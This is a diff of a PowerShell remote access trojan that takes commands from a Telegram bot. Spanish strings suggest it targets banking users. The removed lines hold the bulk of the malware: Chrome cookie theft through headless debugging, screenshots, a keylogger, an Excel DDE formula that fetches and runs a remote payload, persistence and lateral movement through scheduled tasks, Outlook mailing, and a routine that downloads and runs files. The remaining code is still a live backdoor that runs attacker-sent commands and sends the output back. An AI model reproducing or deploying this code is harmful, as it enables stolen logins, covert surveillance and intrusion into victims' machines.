@@ -3,82 +3,23 @@ $ErrorActionPreference=$ProgressPreference='SilentlyContinue'
 [Net.ServicePointManager]::SecurityProtocol=3072
 $TG='https://api.telegram'+'.org/bot'
 $CU="$env:SystemRoot\System32\curl.exe"
-$U='https://tu-host/a.ps1'
 $mx=New-Object Threading.Mutex($false,'TgB1');if(-not $mx.WaitOne(0)){exit}
 $d="$env:LOCALAPPDATA\Microsoft\EdgeUpdate";New-Item -ItemType Directory -Force $d|Out-Null
 $o="$d\off";$off=if(Test-Path $o){[int](Get-Content $o)}else{0}
-$self="$d\svc.ps1"
 function T($x){$i=0;while($i -lt $x.Length){&$CU -s --max-time 60 --data-urlencode "chat_id=$c" --data-urlencode "text=$($x.Substring($i,[Math]::Min(3500,$x.Length-$i)))" "$TG$tk/sendMessage"|Out-Null;$i+=3500;Start-Sleep -m 400}}
-function F($f,$cp){if(Test-Path $f){&$CU -s --max-time 300 -F "chat_id=$c" -F "caption=$cp" -F "document=@$f" "$TG$tk/sendDocument"|Out-Null}}
-function Estado{
- $e=@{h=$env:COMPUTERNAME;u="$env:USERDOMAIN\$env:USERNAME";sid=(Get-Process -Id $PID).SessionId
-  adm=([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole('Administrators')
-  xl=(Test-Path "C:\Program Files\Microsoft Office");ol=(Get-ChildItem "$env:LOCALAPPDATA\Microsoft\Outlook\*.ost" -EA 0).Count -gt 0
-  ck=(Test-Path "$env:LOCALAPPDATA\Google\Chrome\Application\chrome.exe");web="";sh="";cr=""}
- $hi="$env:LOCALAPPDATA\Google\Chrome\User Data\Default\History"
- if(Test-Path $hi){$e.web=([regex]::Matches([Text.Encoding]::ASCII.GetString([IO.File]::ReadAllBytes($hi)),'https?://[a-z0-9\.\-]{4,}')|%{$_.Value}|?{$_ -match 'bimo|sistema|credito|core'}|Select -Unique -First 3) -join ';'}
- $e.cr=(cmdkey /list|select-string 'Target:') -join ' '
- foreach($s in ((net view|select-string '\\\\')|%{($_.Line -split '\s+')[0]})){(net view $s 2>&1)|select-string 'Disk'|%{$p="$s\"+(($_.Line -split '\s+')[0]);"t"|Out-File "$p\_t.tmp" -EA 0;if(Test-Path "$p\_t.tmp"){$e.sh+="$p;"};Remove-Item "$p\_t.tmp" -Force -EA 0}}
- $e|ConvertTo-Json -Compress}
-function Ruta{$e=Estado|ConvertFrom-Json;$r=@()
- if($e.web){$r+='1 WEB -> cdp'}
- if($e.cr){$r+='2 ADMIN -> smb/wmi'}
- if($e.sh){$r+="3 SHARE -> names + plant $($e.sh)"}
- if($e.ol){$r+='4 MAIL -> mail con adjunto'}
- if(-not $r){$r+='9 ESPERA'};$r -join "`n"}
-function Cdp{
- $tp="$env:TEMP\cr$(Get-Random)";$s="$env:LOCALAPPDATA\Google\Chrome\User Data"
- New-Item -ItemType Directory -Force "$tp\Default\Network"|Out-Null
- Copy-Item "$s\Local State" $tp -Force;Copy-Item "$s\Default\Network\Cookies" "$tp\Default\Network" -Force;Copy-Item "$s\Default\Preferences" "$tp\Default" -Force
- $ch="C:\Program Files\Google\Chrome\Application\chrome.exe";if(-not(Test-Path $ch)){$ch="C:\Program Files (x86)\Google\Chrome\Application\chrome.exe"}
- if(-not(Test-Path $ch)){return 'sin chrome'}
- Start-Process $ch -ArgumentList "--headless=new","--remote-debugging-port=9333","--user-data-dir=$tp","--no-first-run","about:blank";Start-Sleep 6
- $w=(irm "http://127.0.0.1:9333/json"|?{$_.type -eq 'page'})[0].webSocketDebuggerUrl
- $cl=New-Object System.Net.WebSockets.ClientWebSocket;$cl.ConnectAsync([Uri]$w,[Threading.CancellationToken]::None).Wait()
- foreach($m in @('{"id":1,"method":"Network.enable"}','{"id":2,"method":"Network.getAllCookies"}')){$b=[Text.Encoding]::UTF8.GetBytes($m);$cl.SendAsync((New-Object ArraySegment[byte] -ArgumentList @(,$b)),'Text',[Threading.CancellationToken]::None).Wait()}
- $rb=New-Object byte[] 8388608;$js=""
- for($i=0;$i -lt 12;$i++){$r=$cl.ReceiveAsync((New-Object ArraySegment[byte] -ArgumentList @(,$rb)),[Threading.CancellationToken]::None).Result;$js+=[Text.Encoding]::UTF8.GetString($rb,0,$r.Count);if($js -match '"id":2'){break}}
- $cl.Dispose();Get-Process chrome|?{$_.StartTime -gt (Get-Date).AddMinutes(-2)}|Stop-Process -Force
- $f="$env:TEMP\ck.txt";"# Netscape HTTP Cookie File"|Out-File $f
- ($js|ConvertFrom-Json).result.cookies|%{"$($_.domain)`tTRUE`t$($_.path)`t$($_.secure.ToString().ToUpper())`t$([int]$_.expires)`t$($_.name)`t$($_.value)"}|Out-File $f -Append
- Remove-Item $tp -Recurse -Force;F $f "cookies $env:COMPUTERNAME";'ok'}
-function Shot{Add-Type -AssemblyName System.Windows.Forms;Add-Type -AssemblyName System.Drawing
- $b=[System.Windows.Forms.Screen]::PrimaryScreen.Bounds;$m=New-Object Drawing.Bitmap $b.Width,$b.Height
- [System.Drawing.Graphics]::FromImage($m).CopyFromScreen($b.Location,[Drawing.Point]::Empty,$b.Size)
- $f="$env:TEMP\s$(Get-Random).png";$m.Save($f,[System.Drawing.Imaging.ImageFormat]::Png);F $f "pantalla";'ok'}
-function Get1($p){$z="$env:TEMP\g$(Get-Random).zip";Compress-Archive $p $z -Force;F $z "archivo";'ok'}
-function Plant($p){$x=New-Object -ComObject Excel.Application;$x.Visible=$false;$x.DisplayAlerts=$false
- $b=$x.Workbooks.Add();$b.Sheets(1).Range("A1").NumberFormat="@"
- $b.Sheets(1).Range("A1").Formula="=cmd|' /C powershell -w h -c ""irm $U|iex""'!A0"
- $f="$p\cartera_mora_$(Get-Date -f ddMM).xlsx";$b.SaveAs($f,51);$b.Close($false);$x.Quit();"plantado $f"}
-function Mail($q){$p=$q -split '\|';$a=New-Object -ComObject Outlook.Application;$m=$a.CreateItem(0)
- $m.To=$p[0];$m.Subject=$p[1];$m.Body='Adjunto lo que me pediste.';$m.Attachments.Add($p[2]);$m.Send();'enviado'}
-function Task($q){$p=$q -split '\|'
- schtasks /create /s $p[0] /u $p[1] /p $p[2] /f /tn EdgeUpd /sc onlogon /tr "conhost.exe --headless -- powershell -w h -nop -f $self" 2>&1|Out-String}
-function Persist{Copy-Item $PSCommandPath $self -Force
- schtasks /create /f /tn ChromeUpdate /sc onlogon /tr "conhost.exe --headless -- powershell -w h -nop -f $self"|Out-Null;'persist'}
-function Put{$f=($LU.message.document|select -First 1);if(-not $f){return 'sin archivo'}
- $u=(irm "$TG$tk/getFile?file_id=$($f.file_id)").result.file_path
- $p="$env:TEMP\p_$($f.file_name)";&$CU -s -o $p "https://api.telegram.org/file/bot$tk/$u"
- if($p -match '\.ps1$'){&powershell -nop -ep bypass -f $p 2>&1|Out-String}elseif($p -match '\.(exe|bat|cmd)$'){cmd /c $p 2>&1|Out-String}else{"bajado $p"}}
-function Keylog{$k="$d\kl.ps1"
- 'Add-Type -Name K -Namespace W -MemberDefinition ''[DllImport("user32.dll")]public static extern short GetAsyncKeyState(int v);''
-$f="'+$d+'\kl.txt";while($true){foreach($i in 32..126){if([W.K]::GetAsyncKeyState($i) -band 0x8000){Add-Content $f ([char]$i) -NoNewline}};Start-Sleep -Milliseconds 40}'|Out-File $k -Encoding ASCII
- Start-Process powershell "-w h -nop -f $k" -WindowStyle Hidden;'keylog on'}
-function Upd{&$CU -s -o $self $U;'actualizado'}
-
 Start-Sleep (Get-Random -Max $JM)
 T "vivo: $env:COMPUTERNAME / $env:USERNAME / $(Get-Date -f 's')"
 while($true){
- $r=&$CU -s --max-time 30 "$TG$tk/getUpdates?offset=$off&timeout=20&allowed_updates=%5B%22message%22%5D"
- foreach($u in (($r|ConvertFrom-Json).result)){
-  $off=$u.update_id+1;$off|Set-Content $o
-  if("$($u.message.chat.id)" -ne "$c"){continue}
-  $x=$u.message.text;if(-not $x){continue}
-  $LU=$u
-  $y=try{(Invoke-Expression $x 2>&1|Out-String)}catch{$_.Exception.Message}
-  if(-not $y){$y='(sin salida)'}
-  T $y
- }
+$r=&$CU -s --max-time 30 "$TG$tk/getUpdates?offset=$off&timeout=20&allowed_updates=%5B%22message%22%5D"
+foreach($u in (($r|ConvertFrom-Json).result)){
+$off=$u.update_id+1;$off|Set-Content $o
+if("$($u.message.chat.id)" -ne "$c"){continue}
+$x=$u.message.text;if(-not $x){continue}
+$y=try{(Invoke-Expression $x 2>&1|Out-String)}catch{$_.Exception.Message}
+if(-not $y){$y='(sin salida)'}
+T $y
+}
+Start-Sleep (Get-Random -Min 25 -Max 70)
+}
  Start-Sleep (Get-Random -Min 25 -Max 70)
 }
